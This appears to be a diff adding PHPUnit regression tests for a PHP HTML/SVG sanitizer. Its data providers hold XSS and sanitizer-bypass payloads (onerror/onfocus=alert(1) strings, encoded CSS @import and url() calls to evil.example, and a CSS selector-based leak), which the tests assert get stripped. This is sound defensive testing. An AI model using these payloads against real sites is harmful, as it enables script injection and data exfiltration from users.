@@ -289,4 +289,112 @@ final class SecurityAdvisoriesTest extends TestCase
             'ampersand kept' => ['<a href="https://example.com/?a=1<!---->&amp;b=2">x</a>', '<a href="https://example.com/?a=1&amp;b=2">x</a>'],
         ];
     }
+
+    /** @dataProvider outputRewriteProvider */
+    public function testOutputIsNotRewrittenAfterTheChecks(int $mode, string $input): void
+    {
+        $output = (new DOMSanitizer($mode))->sanitize($input);
+
+        // Parse the output as a page that inlines it would, and look for handlers.
+        $document = new \DOMDocument();
+        @$document->loadHTML('<!doctype html><body>' . $output . '</body>');
+        foreach ($document->getElementsByTagName('*') as $element) {
+            foreach ($element->attributes as $attribute) {
+                $this->assertStringStartsNotWith('on', strtolower($attribute->name), $output);
+            }
+        }
+    }
+
+    public static function outputRewriteProvider(): array
+    {
+        // Newer libxml2 releases write `<` unescaped in href, so the tag and
+        // declaration cases only reproduce there.
+        return [
+            'inert data URL, then text' => [DOMSanitizer::HTML, '<p><a href="data:image/png,x">t</a>onload" autofocus tabindex=1 onfocus=alert(1) x=<b>y</b></p>'],
+            'inert data URL on img' => [DOMSanitizer::HTML, '<p><img src="data:image/png,x">onload" src=x onerror=alert(1) x=<b>y</b></p>'],
+            'body tag in href' => [DOMSanitizer::HTML, '<p><a href="<body">x</a>" autofocus tabindex=2 onfocus=alert(1) x=<b>y</b></p>'],
+            'html tag in href' => [DOMSanitizer::HTML, '<p><a href="</html>">x</a>" autofocus onfocus=alert(1) x=<b>y</b></p>'],
+            'XML declaration in href' => [DOMSanitizer::HTML, '<a href="<?xml">x</a><style>?>"><img src=x onerror=alert(1)></style>'],
+            'javascript text after a link' => [DOMSanitizer::HTML, '<p><a href="https://example.com/">x</a> src="javascript:" onerror=alert(1) x=<b>y</b></p>'],
+            'SVG inert data URL, then text' => [DOMSanitizer::SVG, '<svg xmlns="http://www.w3.org/2000/svg"><image href="data:image/png,x"/>onload" href="x" onerror=alert(1) z=<g/></svg>'],
+        ];
+    }
+
+    public function testInertDataUrlIsKept(): void
+    {
+        $output = (new DOMSanitizer(DOMSanitizer::HTML))->sanitize('<p><a href="data:image/png,x">t</a> onload text</p>');
+        $this->assertSame('<p><a href="data:image/png,x">t</a> onload text</p>', $output);
+    }
+
+    public function testHtmlWrapperIsRemovedFromSvgOutput(): void
+    {
+        $output = (new DOMSanitizer(DOMSanitizer::SVG))->sanitize('<svg xmlns="http://www.w3.org/2000/svg"><body><g/></body></svg>');
+        $this->assertSame('<svg xmlns="http://www.w3.org/2000/svg"><g/></svg>', $output);
+    }
+
+    public function testXmlDeclarationCanBeKept(): void
+    {
+        $output = (new DOMSanitizer(DOMSanitizer::SVG))->sanitize('<svg xmlns="http://www.w3.org/2000/svg"><g/></svg>', ['remove-xml-tags' => false]);
+        $this->assertSame('<?xml version="1.0" encoding="UTF-8"?><svg xmlns="http://www.w3.org/2000/svg"><g/></svg>', $output);
+    }
+
+    /** @dataProvider foreignStyleReferenceProvider */
+    public function testCharacterReferencesInForeignStyleAreRemoved(string $input): void
+    {
+        $output = (new DOMSanitizer(DOMSanitizer::HTML))->sanitize($input);
+        $this->assertStringNotContainsString('<style', $output);
+    }
+
+    public static function foreignStyleReferenceProvider(): array
+    {
+        return [
+            'import' => ['<svg><style>@&#105;mport "&sol;&sol;evil.example/x.css";</style></svg>'],
+            'url' => ['<svg><style>p{background:url(&sol;&sol;evil.example/x.png)}</style></svg>'],
+            'hex reference' => ['<svg><style>input[value^=s]{background:url(&#x2f;/evil.example/leak)}</style></svg>'],
+            'reference without semicolon' => ['<svg><style>@&#105mport "//evil.example/x.css";</style></svg>'],
+            'MathML' => ['<math><style>@&#105;mport "//evil.example/x.css";</style></math>'],
+        ];
+    }
+
+    public function testCssNestingInForeignStyleIsPreserved(): void
+    {
+        $output = (new DOMSanitizer(DOMSanitizer::HTML))->sanitize('<svg><style>.a{fill:red;&:hover{fill:blue}}</style></svg>');
+        $this->assertStringContainsString('<style>.a{fill:red;&:hover{fill:blue}}</style>', $output);
+    }
+
+    public function testReferenceInHtmlStyleIsPreserved(): void
+    {
+        // Outside foreign content the browser does not decode references in <style>.
+        $output = (new DOMSanitizer(DOMSanitizer::HTML))->sanitize('<div><style>a::after{content:"&amp;"}</style></div>');
+        $this->assertStringContainsString('content:"&amp;"', $output);
+    }
+
+    /** @dataProvider presentationAttributeResourceProvider */
+    public function testPresentationAttributesCannotLoadExternalResources(int $mode, string $input): void
+    {
+        $output = (new DOMSanitizer($mode))->sanitize($input);
+        $this->assertStringNotContainsString('evil.example', $output);
+    }
+
+    public static function presentationAttributeResourceProvider(): array
+    {
+        return [
+            'mask image-set, HTML' => [DOMSanitizer::HTML, '<svg><rect mask="image-set(\'https://evil.example/x.png\' 1x)"/></svg>'],
+            'mask image-set, SVG' => [DOMSanitizer::SVG, '<svg xmlns="http://www.w3.org/2000/svg"><rect mask="image-set(\'https://evil.example/x.png\' 1x)"/></svg>'],
+            'filter cross-fade' => [DOMSanitizer::SVG, '<svg xmlns="http://www.w3.org/2000/svg"><rect filter="cross-fade(\'//evil.example/x.png\', red)"/></svg>'],
+            'url without slashes' => [DOMSanitizer::HTML, '<svg><rect mask="url(http:evil.example/x.png)"/></svg>'],
+            'https without slashes' => [DOMSanitizer::SVG, '<svg xmlns="http://www.w3.org/2000/svg"><rect fill="url(https:evil.example/x.svg#p)"/></svg>'],
+            '@property initial-value' => [DOMSanitizer::HTML, '<style>@property --x{syntax:"<string>";inherits:false;initial-value:"https://evil.example/x.png";} div{background-image:image-set(var(--x) 1x)}</style><div>x</div>'],
+            '@property, protocol-relative' => [DOMSanitizer::HTML, '<style>@property --y{syntax:\'*\';inherits:false;initial-value:\'//evil.example/x.png\'} p{background:image-set(var(--y) 1x)}</style><p>x</p>'],
+        ];
+    }
+
+    public function testSafePresentationAttributesArePreserved(): void
+    {
+        $output = (new DOMSanitizer(DOMSanitizer::SVG))->sanitize('<svg xmlns="http://www.w3.org/2000/svg"><rect mask="url(#m)" fill="url(#g)" filter="url(#f)"/></svg>');
+        $this->assertSame('<svg xmlns="http://www.w3.org/2000/svg"><rect mask="url(#m)" fill="url(#g)" filter="url(#f)"/></svg>', $output);
+
+        $output = (new DOMSanitizer(DOMSanitizer::HTML))->sanitize('<style>@property --c{syntax:"<color>";inherits:false;initial-value:red}</style><p>x</p>');
+        $this->assertStringContainsString('initial-value:red', $output);
+    }
 }
